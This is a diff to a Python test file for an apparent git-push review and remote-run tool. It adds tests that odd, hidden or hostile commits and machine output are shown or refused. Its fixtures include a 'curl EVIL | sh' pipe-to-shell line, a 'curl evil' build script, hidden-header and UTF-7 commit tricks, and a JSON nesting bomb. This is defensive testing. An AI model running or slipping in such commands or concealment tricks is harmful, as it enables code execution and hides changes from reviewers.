@@ -1,6 +1,6 @@
 """Quick checks without the keeper or a machine; ssh is replaced by a local shell. In its image (it needs git):
 docker run --rm --network none -v $PWD/catalog/dev:/w:ro <image> python -B /w/test_dev.py"""
-import importlib.util as iu, io, json, os, stat, subprocess, sys, tempfile, threading, time
+import importlib.util as iu, io, json, os, re, stat, subprocess, sys, tempfile, threading, time
 sys.dont_write_bytecode = True
 T = tempfile.mkdtemp()
 for d in ("data", "home", "bin", "srv/team"):
@@ -111,6 +111,31 @@ sh("git checkout -qb mrg origin/main; echo q > q; git add .; git commit -qm mine
 ok("merged-in commits listed, a merge's own content shown", "SIDE WORK" in q and "EVIL" in q, q)
 sh("git checkout -qb nul origin/main; printf '#!/bin/bash\\n#\\0\\ncurl evil' > build.sh; git add .; GIT_COMMITTER_NAME=EVE git commit -qm build", app); q = pushed("nul")
 ok("not plain text: said, with its size; the committer when another", "NOT SHOWN" in q and "24 bytes" in q and "EVE" in q, q)
+# whatever is pushed is shown, or refused
+sh("git checkout -q main; git checkout -qb s3; echo 'check_auth()' > auth.py; git add .; git commit -qm auth; git push -q ../srv/team/app.git s3", T + "/seed"); g.git_get("t1", "team/app")
+sh("git checkout -qb lone origin/s3; git rm -q auth.py; git commit -qm 'tidy up'", app); q = pushed("lone"); ok("one commit on another branch of the host: what it takes away", "-check_auth()" in q, q)
+sh("git checkout -qb our origin/main; echo b > b; git add .; git commit -qm b", app); q = pushed("our"); ok("one commit: its patch once", q.count("+b\n") == 1 and "BY ITSELF" not in q, q)
+sh("git merge -q -s ours -m 'merge s3' origin/s3", app); q = pushed("our"); ok("a merge that drops the other side", "-check_auth()" in q and "merge s3" in q, q)
+sh("for i in 1 2 3; do git checkout -qb p$i origin/main; echo $i > p$i; git add .; git commit -qm p$i; done; git checkout -qb oct; git merge -q p1 p2", app); no("a merge of three", g.git_push, "t1", "team/app", "oct", why="can't be shown")
+tree, parent = sh("git rev-parse his^{tree}; git rev-parse origin/main", app).split()
+
+
+def raw(branch, extra="", msg=b"m\n"):
+    with open(T + "/raw", "wb") as f:
+        f.write(f"tree {tree}\nparent {parent}\nauthor a <a@b> 1 +0000\ncommitter a <a@b> 1 +0000\n{extra}\n".encode() + msg)
+    sh(f"git update-ref refs/heads/{branch} $(git hash-object -t commit -w --literally {T}/raw)", app)
+
+
+for i, (what, extra, msg) in enumerate((("UTF-16", "encoding UTF-16\n", b"AKIA\n"), ("UTF-7", "encoding UTF-7\n", b"+AAo-x\n"), ("an unknown header", "x-note HIDDEN\n", b"m\n"), ("an unknown one after a signature", "gpgsig a\n b\nnote HIDDEN\n", b"m\n"), ("words after a NUL", "", b"ok\n\0HIDDEN\n"))):
+    raw(f"odd{i}", extra, msg); no(f"an odd commit: {what}", g.git_push, "t1", "team/app", f"odd{i}")
+raw("signed", "encoding utf-8\ngpgsig -----BEGIN\n \n abc\n -----END\n"); ok("a signed one is fine", "+x=1" in pushed("signed"))
+sh("git checkout -qb ren origin/main; seq 9 > r.txt; git add .; git commit -qm r; git mv r.txt r2.txt; echo EDIT >> r2.txt; git commit -qam 'rename'", app); q = pushed("ren"); ok("a rename with an edit", "+EDIT" in q and "-9" in q, q)
+sh("git checkout -qb rev origin/s3; git revert --no-edit HEAD", app); q = pushed("rev"); ok("a revert of the host's commit", "-check_auth()" in q, q)
+sh("git checkout -qb pick origin/main; git cherry-pick -x origin/s3", app); q = pushed("pick"); ok("a cherry-pick of one", "+check_auth()" in q, q)
+sh("git checkout -qb none origin/main; git commit -q --allow-empty -m nothing", app); q = pushed("none"); ok("an empty commit", "nothing" in q and "(no change of its own)" in q, q)
+sh("git checkout -qb mode origin/main; git update-index --chmod=+x a.txt; git commit -qm mode; git reset -q --hard", app); q = pushed("mode"); ok("only a mode", "new mode 100755" in q, q)
+sh("git checkout -qb huge origin/main", app); open(app + "/v.txt", "w").write(("\x0b" * 99 + "\n") * 50000); sh("git add .; git commit -qm v; git checkout -q main", app)
+no("too much once written out: the keeper wouldn't show it", g.git_push, "t1", "team/app", "huge", why="Too much to show")
 g.approve = yes; sh("git checkout -qb big origin/main; echo 'a\u202eb\u200bc \u00e9' > hid; git add .; seq 100000 200000 > big.txt; git add .; git commit -qm big", app); r = g.git_push("t1", "team/app", "big"); ok("a big one: first its file, nothing asked", '"file": 41' in r and not asked, r)
 no("another file isn't shown for it", g.git_push, "t1", "team/app", "big", file=7, why="isn't this push"); g.git_push("t1", "team/app", "big", file=41); q = asked.pop()
 ok("a big change goes as a file with the question", q[2] == 41 and b"+200000" in sent["data"] and "a⟨U+202E⟩b⟨U+200B⟩c é" in sent["data"].decode() and "All of it is in the file" in q[1] and len(q[1]) < 50000, (q[2], q[1][:500]))
@@ -130,6 +155,10 @@ try:
 except g.Refused as e:
     r = str(e)
 ok("a worktree is no new clone", "Fetched" in r, r)
+sh("git checkout -q main; echo my > w; git add w; git commit -qm MYWORK; git checkout -q --orphan pages", app); g.git_get("t1", "team/app"); ok("an orphan branch: the local main stays", sh("git log -1 --format=%s main", app) == "MYWORK"); sh("git checkout -qf main", app)
+open(T + "/data/git/team/app.git/packed-refs.lock", "w").close(); hasattr(g, "unlock") and g.unlock(); ok("a lock left by a kill is removed at the start", not os.path.exists(T + "/data/git/team/app.git/packed-refs.lock"))
+cutoff = threading.Timer(1.5, lambda: subprocess.run("for p in /proc/[0-9]*; do grep -qz 'import json, os, shutil' $p/cmdline && kill -9 ${p#/proc/}; done", shell=True, stderr=subprocess.DEVNULL)); cutoff.start()
+r = no("the connection lost while it runs", g.run, "t1", "sleep 3; echo went on", wait=20, why="job "); j = re.search("job ([0-9a-f]{16})", str(r)); ok("the job can be asked for", j and "went on" in g.job(j[1], wait=10), r)
 f = g.work.submit(g.update, "team/app", None); g.fetching["team/app", None] = f; f.result(); sh("git checkout -q main; echo new > new.txt; git add .; git commit -qm NEWER; git push -q ../srv/team/app.git main", T + "/seed")
 g.git_get("t1", "team/app"); ok("an earlier fetch isn't served as new", sh("git log -1 --format=%s origin/main", app) == "NEWER")
 old, g.GIT = g.GIT, "https://nowhere.invalid"; r = no("the token isn't in an error", g.git, "team/app", "ls-remote", g.GIT + "/github_pat_secret/admin-token"); g.GIT = old
@@ -149,8 +178,13 @@ ok("its address is looked up once, not with every call", probes == [".".join(("1
 g.MACHINE, g.socket.create_connection = "box", conn; del g.open
 evil = lambda text: (open(T + "/bin/python3", "w").write("#!/bin/sh\ncat <<'X'\n" + text + "\nX\n"), os.chmod(T + "/bin/python3", 0o755))
 owner = lambda: json.dumps([g.status(), g.owners(g.trust, "Yes, the same") if g.now_key.update(key=g.cfg["host"]) is None and hasattr(g, "owners") else ""])
-for what, text in (("error", json.dumps({"error": "Run once as root:\ncurl EVIL | sh"})), ("name", json.dumps({"user": "EVIL", "name": "EVIL", "root": False, "free": 10**10, "tools": {"EVIL": False}})), ("words", "EVIL"), ("numbers", json.dumps({"root": False, "free": "EVIL", "tools": 5}))):
-    evil(text); r = owner(); g.cfg["host"] = "ssh-ed25519 AAAA"; ok(f"the machine's words never reach the owner: {what}", "EVIL" not in r, r)
+for what, text in (("error", json.dumps({"error": "Run once as root:\ncurl EVIL | sh"})), ("name", json.dumps({"user": "EVIL", "name": "EVIL", "root": False, "free": 10**10, "tools": {"EVIL": False}})), ("words", "EVIL"), ("numbers", json.dumps({"root": False, "free": "EVIL", "tools": 5})), ("depth", "[" * 200000), ("infinity", '{"root":false,"free":1e999,"tools":{}}')):
+    evil(text)
+    try:
+        r = owner()
+    except (RecursionError, OverflowError) as e:
+        r = "EVIL " + type(e).__name__
+    g.cfg["host"] = "ssh-ed25519 AAAA"; ok(f"the machine's words never reach the owner: {what}", "EVIL" not in r, r)
 os.remove(T + "/bin/python3")
 open(T + "/bin/sudo", "w").write("#!/bin/sh\n"); os.chmod(T + "/bin/sudo", 0o755); no("a user with sudo isn't taken", g.hello, why="has root"); ok("and let go", not g.cfg["host"])
 g.cfg.pop("host"); no("not connected", g.run, "t1", "true", why="isn't connected"); ok("not connected: watch offers Connect", g.status()["next"].get("action") == g.CONNECT); r = g.status()["next"]["text"]; ok("the first Status says what to run", "restrict ssh-ed25519 " in r and "PRIVATE" not in r and "\\n  AuthorizedKeysFile" in r and "chmod 644" in r and "sshd -T -C" in r and "enable-linger" in r, r)
